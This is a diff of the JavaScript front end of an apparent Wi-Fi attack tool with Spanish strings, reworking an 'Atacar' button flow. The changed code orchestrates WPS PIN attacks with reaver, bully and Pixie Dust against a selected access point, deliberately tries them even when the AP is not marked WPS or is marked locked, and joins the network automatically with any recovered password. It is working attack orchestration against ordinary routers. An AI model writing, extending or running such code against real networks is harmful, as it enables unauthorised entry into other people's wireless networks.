@@ -215,13 +215,12 @@ function logToolOutput(tag, text, level = 'info') {
   window._lastToolOutput = { tag, at: Date.now(), text: raw };
   try { console.debug('[' + tag + '] salida completa:\n' + raw); } catch (e) { /* consola */ }
   const lines = raw.split('\n');
-  if (lines.length <= 24) { log(`[${tag}]\n${raw.trim()}`, level); return; }
-  const head = lines.slice(0, 8).join('\n');
-  const tail = lines.slice(-16).join('\n');
-  log(`[${tag}] salida de ${lines.length} lineas (inicio y final; completa en window._lastToolOutput):\n${head}\n... (${lines.length - 24} lineas omitidas) ...\n${tail}`, level);
+  log(`[${tag}] salida real (${lines.length} lineas):\n${raw.trim()}`, level);
 }
 window.exportLogs = async function () {
   const lines = _logHist.map((e) => e.line);
+  const tool = window._lastToolOutput;
+  if (tool && tool.text) lines.push('', '=== Salida completa: ' + tool.tag + ' ===', tool.text);
   if (!lines.length) { log('[logs] no hay logs para exportar.', 'warn'); return false; }
   try {
     const r = await window.__invoke('export_console_log', { lines });
@@ -1767,6 +1766,7 @@ listen('linux-output', (ev) => {
     if (!line) return;
     const isErr = p.stream === 'stderr';
     log(`[linux${isErr ? ' err' : ''}] ${line}`, isErr ? 'warn' : 'linux');
+    liveAppend(line + '\n', isErr ? 'stderr' : 'stdout');
   } catch (e) { /* la consola nunca debe romper el streaming */ }
 });
 
@@ -4072,32 +4072,31 @@ window._ensureAdapterForAttack = async function () {
 
 // ── Ataque simple (UI: logs + Atacar/Detener) ───────────────────────────
 window.syncAttackModeUi = function () {
-  const mode = String((($('attack-mode') || {}).value || 'auto')).toLowerCase();
+  const mode = String((($('attack-mode') || {}).value || 'handshake')).toLowerCase();
   const btn = $('simple-attack-btn');
   const label = $('simple-target-meta');
+  const pinWrap = $('mx-pin-wrap');
+  if (pinWrap) pinWrap.style.display = mode === 'wps' ? 'flex' : 'none';
   if (btn) {
     if (mode === 'wps') {
-      btn.textContent = '⚡ Atacar WPS (PIN)';
+      btn.textContent = '⚡ Atacar WPS';
       btn.style.background = '#7c3aed';
       btn.style.color = '#fff';
-      btn.title = 'Lanza el ataque WPS PIN nativo (AIC) contra el objetivo seleccionado';
-    } else if (mode === 'handshake') {
+      btn.title = 'Intento WPS integrado (Pixie/online/bully) en el motor Linux';
+    } else {
       btn.textContent = '⚡ Atacar handshake';
       btn.style.background = '#0ea5e9';
       btn.style.color = '#fff';
-      btn.title = 'Lanza captura/crack de handshake (sin WPS)';
-    } else {
-      btn.textContent = '⚡ Atacar';
-      btn.style.background = '';
-      btn.style.color = '';
-      btn.title = 'Auto: intenta WPS si está activo; si no, handshake';
+      btn.title = 'Captura/crack de handshake (sin WPS)';
     }
   }
-  if (label && mode === 'wps') {
-    label.dataset.base = label.dataset.base || label.textContent || '';
-    label.textContent = 'Modo WPS: selecciona una red con WPS y pulsa Atacar WPS (PIN).';
-  } else if (label && label.dataset.base) {
-    label.textContent = label.dataset.base;
+  if (label) {
+    if (mode === 'wps') {
+      label.dataset.base = label.dataset.base || label.textContent || '';
+      label.textContent = 'Modo WPS: intenta Pixie/online/bully; si la red no está marcada como WPS, igual intenta.';
+    } else if (label.dataset.base) {
+      label.textContent = label.dataset.base;
+    }
   }
 };
 document.addEventListener('DOMContentLoaded', () => { try { window.syncAttackModeUi(); } catch {} });
@@ -4105,7 +4104,7 @@ document.addEventListener('DOMContentLoaded', () => {
   const seg = document.getElementById('attackModeSeg');
   const sel = document.getElementById('attack-mode');
   if (!seg || !sel) return;
-  const syncActive = () => { const m = String(sel.value || 'auto').toLowerCase(); seg.querySelectorAll('.seg-btn').forEach(b => b.classList.toggle('active', b.dataset.mode === m)); };
+  const syncActive = () => { const m = String(sel.value || 'handshake').toLowerCase(); seg.querySelectorAll('.seg-btn').forEach(b => b.classList.toggle('active', b.dataset.mode === m)); };
   seg.querySelectorAll('.seg-btn').forEach(b => b.addEventListener('click', () => { sel.value = b.dataset.mode; syncActive(); window.syncAttackModeUi && window.syncAttackModeUi(); }));
   syncActive();
   window.syncAttackModeUi && window.syncAttackModeUi();
@@ -4194,7 +4193,7 @@ async function resolveTargetClient(bssid, ch, opts = {}) {
 
 window.simpleAttack = async function () {
   // Snapshot del modo de ataque al CLIC (no releer tras esperas).
-  const attackMode = String((($('attack-mode') || {}).value || 'auto')).toLowerCase();
+  const attackMode = String((($('attack-mode') || {}).value || 'handshake')).toLowerCase();
   if (window._simpleOrchestrating) {
     log('El ataque anterior aún está cerrando; se espera (máx 20 s)…', 'warn');
     const t0 = Date.now();
@@ -4250,100 +4249,62 @@ window.simpleAttack = async function () {
       }
     }
 
-    // Fase WPS (Linux/reaver) si procede.
-    // 1.0.153: usa el PIN de mx-pin si existe; si no, Pixie y, en modo solo-WPS,
-    // una segunda pasada sin Pixie (PIN acotado) mientras quede tiempo.
+    // Fase WPS (Linux/reaver/bully) en modo WPS. Si la red no está marcada
+    // como WPS activa, se intenta igual: el modo WPS no depende de la detección.
     const wpsMode = attackMode === 'wps';
-    const autoMode = attackMode === 'auto';
-    if ((wpsMode || autoMode) && !window._simpleStop) {
+    if (wpsMode && !window._simpleStop) {
       const wpsKnown = wpsIsKnownActive(bssid);
       const wpsLocked = wpsIsLocked(bssid);
-      const canTryWps = wpsMode || (wpsKnown && !wpsLocked);
-      if (canTryWps) {
-        const pinRaw = valOrEmpty($('mx-pin')?.value || '');
-        const manualPin = /^\d{7,8}$/.test(pinRaw) ? pinRaw : null;
-        if (pinRaw && !manualPin) log('[WPS] PIN de mx-pin invalido (7 u 8 digitos); se ignora.', 'warn');
-        const reaverSecs = linuxSeconds('reaverSeconds', 300);
-        const bullySecs = linuxSeconds('bullySeconds', 300);
-        const attempts = [];
-        if (manualPin) {
-          attempts.push({ tool: 'reaver', pin: manualPin, pixie: false, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin}` });
-          attempts.push({ tool: 'reaver', pin: manualPin, pixie: true, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin} + Pixie` });
-          attempts.push({ tool: 'bully', pin: manualPin, pixie: false, seconds: bullySecs, label: `Bully PIN manual ${manualPin}` });
-        } else {
-          attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs, label: 'Reaver Pixie Dust' });
-          if (wpsMode) attempts.push({ tool: 'reaver', pin: null, pixie: false, seconds: reaverSecs, label: 'Reaver PIN sin Pixie (2a pasada)' });
-          attempts.push({ tool: 'bully', pin: null, pixie: false, seconds: bullySecs, label: 'Bully online' });
-        }
-        let wpsGot = false;
-        for (const at of attempts) {
-          if (window._simpleStop || wpsGot) break;
-          const toolLabel = at.tool === 'bully' ? 'bully' : 'reaver';
-          log(`[WPS] (Linux) ${toolLabel} ${at.label} contra ${ssid||bssid} CH${ch||'?'}…`, 'warn');
-          updateProgress && updateProgress(10, `WPS Linux (${toolLabel}): ${at.label}…`);
-          try {
-            const wr = at.tool === 'bully'
-              ? await window.__invoke('linux_bully_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds })
-              : await window.__invoke('linux_reaver_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds });
-            try { if (wr && wr.output) renderWpsResult(wr.output); } catch (e) { /* panel best-effort */ }
-            if (wr && wr.pin) {
-              const pinEl = $('mx-pin');
-              if (pinEl && !pinEl.value) pinEl.value = wr.pin;
-            }
-            if (wr && (wr.psk || wr.pin)) {
-              log('[WPS] ' + (wr.message || 'PIN/PSK obtenidos'), 'ok');
-              if (wr.psk) {
-                try { await window.__invoke('wifi_connect', { ssid, password: wr.psk, bssid }); } catch (e) { /* best-effort */ }
-                if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'PSK recuperada por WPS (Linux): ' + wr.psk);
-                try { flowResult('PSK recuperada por WPS (Linux): ' + wr.psk); } catch (e) {}
-                window._simpleOrchestrating = false;
-                return;
-              }
-              wpsGot = true;
-            } else {
-              log(`[WPS] Sin PIN/PSK (${at.label}): ` + (wr?.message || 'sin resultado'), 'warn');
-            }
-          } catch (e) {
-            log(`[WPS] ${toolLabel} Linux fallo (${at.label}): ` + e, 'warn');
-          }
-        }
-        // Fase Pixie offline (pixiewps): solo si se capturaron valores PKE/PKR/etc. previamente.
-        if (!window._simpleStop && !wpsGot) {
-          const pke = valOrEmpty(window._pixiePke || '');
-          const pkr = valOrEmpty(window._pixiePkr || '');
-          const ehash1 = valOrEmpty(window._pixieEh1 || '');
-          const ehash2 = valOrEmpty(window._pixieEh2 || '');
-          const authkey = valOrEmpty(window._pixieAk || '');
-          const nonce = valOrEmpty(window._pixieNonce || '');
-          if (pke && pkr && ehash1 && ehash2 && authkey) {
-            log('[WPS] (Linux) pixiewps offline contra ' + (ssid||bssid) + ' CH' + (ch||'?') + '…', 'warn');
-            try {
-              const pr = await window.__invoke('linux_pixiewps', {
-                bssid, channel: ch || 0, pke, pkr, ehash1, ehash2, authkey,
-                e_nonce: nonce || null, seconds: linuxSeconds('pixiewpsSeconds', 120)
-              });
-              try { if (pr && pr.output) renderWpsResult(pr.output); } catch (e) {}
-              if (pr && pr.pin) {
-                const pinEl = $('mx-pin');
-                if (pinEl && !pinEl.value) pinEl.value = pr.pin;
-              }
-              if (pr && (pr.psk || pr.pin)) {
-                log('[WPS] ' + (pr.message || 'PIN obtenido por pixiewps'), 'ok');
-                wpsGot = true;
-              } else {
-                log('[WPS] pixiewps sin PIN: ' + (pr?.message || 'sin resultado'), 'warn');
-              }
-            } catch (e) {
-              log('[WPS] pixiewps Linux fallo: ' + e, 'warn');
-            }
-          } else {
-            log('[WPS] pixiewps saltado: no hay valores PKE/PKR/E-Hash/AuthKey capturados (captura M2/M4 primero).', 'info');
-          }
-        }
-      } else if (autoMode) {
-        log('[WPS] Saltado (no marcado como WPS activo/usable).', 'info');
+      if (!wpsKnown) log('[WPS] La red no está marcada como WPS activa; se intenta igual (modo WPS).', 'warn');
+      if (wpsLocked) log('[WPS] AP marcado LOCKED; se intenta igual.', 'warn');
+      const pinRaw = valOrEmpty($('mx-pin')?.value || '');
+      const manualPin = /^\d{7,8}$/.test(pinRaw) ? pinRaw : null;
+      if (pinRaw && !manualPin) log('[WPS] PIN de mx-pin invalido (7 u 8 digitos); se ignora.', 'warn');
+      const reaverSecs = linuxSeconds('reaverSeconds', 300);
+      const bullySecs = linuxSeconds('bullySeconds', 300);
+      const attempts = [];
+      if (manualPin) {
+        attempts.push({ tool: 'reaver', pin: manualPin, pixie: false, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin}` });
+        attempts.push({ tool: 'reaver', pin: manualPin, pixie: true, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin} + Pixie` });
+        attempts.push({ tool: 'bully', pin: manualPin, pixie: false, seconds: bullySecs, label: `Bully PIN manual ${manualPin}` });
+      } else {
+        attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs, label: 'Reaver Pixie Dust' });
+        attempts.push({ tool: 'reaver', pin: null, pixie: false, seconds: reaverSecs, label: 'Reaver PIN sin Pixie (2a pasada)' });
+        attempts.push({ tool: 'bully', pin: null, pixie: false, seconds: bullySecs, label: 'Bully online' });
       }
-      if (wpsMode && !window._simpleStop) {
+      let wpsGot = false;
+      for (const at of attempts) {
+        if (window._simpleStop || wpsGot) break;
+        const toolLabel = at.tool === 'bully' ? 'bully' : 'reaver';
+        log(`[WPS] (Linux) ${toolLabel} ${at.label} contra ${ssid||bssid} CH${ch||'?'}…`, 'warn');
+        updateProgress && updateProgress(10, `WPS Linux (${toolLabel}): ${at.label}…`);
+        try {
+          const wr = at.tool === 'bully'
+            ? await window.__invoke('linux_bully_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds })
+            : await window.__invoke('linux_reaver_auto', { bssid, channel: ch || 0, pin: at.pin, pixie: at.pixie, seconds: at.seconds });
+          try { if (wr && wr.output) renderWpsResult(wr.output); } catch (e) { /* panel best-effort */ }
+          if (wr && wr.pin) {
+            const pinEl = $('mx-pin');
+            if (pinEl && !pinEl.value) pinEl.value = wr.pin;
+          }
+          if (wr && (wr.psk || wr.pin)) {
+            log('[WPS] ' + (wr.message || 'PIN/PSK obtenidos'), 'ok');
+            if (wr.psk) {
+              try { await window.__invoke('wifi_connect', { ssid, password: wr.psk, bssid }); } catch (e) { /* best-effort */ }
+              if (typeof setAttackResultBanner === 'function') setAttackResultBanner('ok', 'PSK recuperada por WPS (Linux): ' + wr.psk);
+              try { flowResult('PSK recuperada por WPS (Linux): ' + wr.psk); } catch (e) {}
+              window._simpleOrchestrating = false;
+              return;
+            }
+            wpsGot = true;
+          } else {
+            log(`[WPS] Sin PIN/PSK (${at.label}): ` + (wr?.message || 'sin resultado'), 'warn');
+          }
+        } catch (e) {
+          log(`[WPS] ${toolLabel} Linux fallo (${at.label}): ` + e, 'warn');
+        }
+      }
+      if (!window._simpleStop) {
         log('[WPS] Modo solo-WPS terminado.', 'warn');
         return;
       }
